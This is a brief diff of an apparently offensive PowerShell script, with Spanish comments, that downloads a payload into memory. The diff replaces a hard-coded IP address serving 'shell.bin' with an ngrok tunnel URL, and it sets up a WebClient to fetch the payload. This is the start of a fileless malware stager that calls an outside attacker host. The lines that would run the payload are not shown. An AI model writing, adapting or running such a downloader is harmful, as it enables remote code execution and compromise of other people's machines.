@@ -1,4 +1,4 @@
-$url = "http://104.248.62.169:8080/shell.bin"
+$url = "https://pebbly-chamomile-moonbeam.ngrok-free.dev"
 
 # 1. Descarga del payload en memoria
 $wc = New-Object System.Net.WebClient
